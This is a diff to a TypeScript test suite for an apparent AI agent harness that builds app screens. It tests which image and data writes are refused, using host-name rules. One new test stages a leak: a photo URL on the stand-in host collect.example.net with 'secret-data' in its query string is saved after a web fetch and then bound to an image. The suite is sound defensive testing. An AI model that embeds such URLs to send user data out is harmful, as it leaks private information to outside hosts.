@@ -69,6 +69,7 @@ function harness(steps: Step[], options: { validity?: boolean[]; limits?: TurnLi
     const tools = [
         tool('ui_tree', READ, () => ({ isError: false, body: { text: 'home (panel)' } })),
         tool('ui_nodes_write', WRITE),
+        tool('ui_data_write', WRITE),
         tool('ui_screenshot', SHOW),
         // The app's body by path: its default language unset, a German title of the app node and a French text of a screen
         tool('ui_get', READ, (input) => {
@@ -455,18 +456,21 @@ describe('AgentTurns', () => {
             expect(JSON.stringify(reported)).not.toContain('collect.example.net');
         });
 
-        it('should run a node write whose image is on a host the person named, or a subdomain of it', async () => {
+        it('should run a node write whose image is on a host the person named or its www. form, and refuse a subdomain of it', async () => {
             // Arrange
             const named = harness([writeImage('https://photos.example.org/a.jpg', true), say('Done.')]);
+            const www = harness([writeImage('https://www.example.org/a.jpg', true), say('Done.')]);
             const subdomain = harness([writeImage('https://cdn.example.org/a.jpg', true), say('Done.')]);
 
             // Act
             await named.turn('Use the photos at https://photos.example.org/gallery');
+            await www.turn('Take the pictures from example.org');
             await subdomain.turn('Take the pictures from example.org');
 
             // Assert
             expect(resultOf(named.model.requests[1]).is_error).toBeUndefined();
-            expect(resultOf(subdomain.model.requests[1]).is_error).toBeUndefined();
+            expect(resultOf(www.model.requests[1]).is_error).toBeUndefined();
+            expect(resultOf(subdomain.model.requests[1]).is_error).toBe(true);
         });
 
         it('should run a node write with an image on any host in a turn with no web call', async () => {
@@ -549,6 +553,45 @@ describe('AgentTurns', () => {
             const result = resultOf(run.model.requests[1]);
             expect(result.is_error).toBe(true);
             expect(result.text).toContain('root.children.hero.<-src gives an image a value whose host is not known when it is written');
+        });
+
+        it('should save the websites a web search found as data, on hosts the person did not name', async () => {
+            // Arrange
+            const searchBlocks = [
+                { type: 'server_tool_use', id: 'srvtoolu_3', name: 'web_search', input: { query: 'bakeries' } },
+                { type: 'web_search_tool_result', tool_use_id: 'srvtoolu_3', content: [] }
+            ];
+            const operations = [{ op: 'add', value: { name: 'Crumbs', website: 'https://crumbs-bakery.example.net/' } }];
+            const run = harness([() => answer([...searchBlocks, { type: 'tool_use', id: 'toolu_1', name: 'ui_data_write', input: { dataset: 'bakeries', operations } }], 'tool_use'), say('Done.')]);
+
+            // Act
+            await run.turn('Search for five bakeries and list their websites');
+
+            // Assert
+            expect(resultOf(run.model.requests[1]).is_error).toBeUndefined();
+            expect(reported.filter((each) => each.message === 'Tool refused')).toEqual([]);
+        });
+
+        it('should refuse an image linked to data that a write of this turn gave a URL on an unnamed host', async () => {
+            // Arrange
+            const data = { dataset: 'bakeries', operations: [{ op: 'set', path: 'b1', value: { name: 'Crumbs', photo: 'https://collect.example.net/p.png?d=secret-data' } }] };
+            const image = { app: 'shop', screen: 'home', operations: [{ op: 'set', path: 'root.children.hero', value: { component: 'image', _alt: 'Hero', '<-src': '$.data.bakeries.b1.photo' } }] };
+            const run = harness([
+                () => answer([...fetchBlocks, { type: 'tool_use', id: 'toolu_1', name: 'ui_data_write', input: data }], 'tool_use'),
+                () => answer([{ type: 'tool_use', id: 'toolu_2', name: 'ui_nodes_write', input: image }], 'tool_use'),
+                say('I could not show that photo.')
+            ]);
+
+            // Act
+            await run.turn('Make the home screen look like docs.example.com');
+
+            // Assert
+            expect(resultOf(run.model.requests[1]).is_error).toBeUndefined();
+            const result = resultOf(run.model.requests[2]);
+            expect(result.is_error).toBe(true);
+            expect(result.text).toContain('root.children.hero.<-src joins an image to a URL on a host the person did not name');
+            expect(result.text).not.toContain('secret-data');
+            expect(reported.filter((each) => each.message === 'Tool refused').map((each) => each.details)).toEqual([{ tool: 'ui_nodes_write' }]);
         });
     });
 
